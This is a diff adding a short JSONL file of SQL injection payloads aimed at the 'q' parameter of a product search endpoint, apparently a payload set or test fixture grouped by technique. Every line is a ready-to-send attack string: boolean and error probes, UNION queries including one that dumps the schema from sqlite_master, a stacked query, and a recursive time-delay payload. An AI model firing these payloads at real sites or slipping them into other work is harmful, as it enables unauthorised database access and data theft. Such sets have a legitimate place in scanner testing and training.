@@ -1,0 +1,7 @@
+{"path": "/rest/products/search", "method": "GET", "location": "query", "param": "q", "raw": "apple' OR '1'='1'))-- ", "decoded": "apple' OR '1'='1'))-- ", "family": "boolean"}
+{"path": "/rest/products/search", "method": "GET", "location": "query", "param": "q", "raw": "apple' AND '1'='2'))-- ", "decoded": "apple' AND '1'='2'))-- ", "family": "boolean"}
+{"path": "/rest/products/search", "method": "GET", "location": "query", "param": "q", "raw": "')) UNION SELECT 1,2,3,4,5,6,7,8,9-- ", "decoded": "')) UNION SELECT 1,2,3,4,5,6,7,8,9-- ", "family": "union"}
+{"path": "/rest/products/search", "method": "GET", "location": "query", "param": "q", "raw": "')) UNION SELECT 1,sql,3,4,5,6,7,8,9 FROM sqlite_master-- ", "decoded": "')) UNION SELECT 1,sql,3,4,5,6,7,8,9 FROM sqlite_master-- ", "family": "union"}
+{"path": "/rest/products/search", "method": "GET", "location": "query", "param": "q", "raw": "apple'", "decoded": "apple'", "family": "error"}
+{"path": "/rest/products/search", "method": "GET", "location": "query", "param": "q", "raw": "apple')) ; SELECT sqlite_version()-- ", "decoded": "apple')) ; SELECT sqlite_version()-- ", "family": "stacked"}
+{"path": "/rest/products/search", "method": "GET", "location": "query", "param": "q", "raw": "apple' AND 1=(WITH RECURSIVE c(x) AS (SELECT 1 UNION ALL SELECT x+1 FROM c WHERE x<3000000) SELECT count(*) FROM c)))-- ", "decoded": "apple' AND 1=(WITH RECURSIVE c(x) AS (SELECT 1 UNION ALL SELECT x+1 FROM c WHERE x<3000000) SELECT count(*) FROM c)))-- ", "family": "time"}
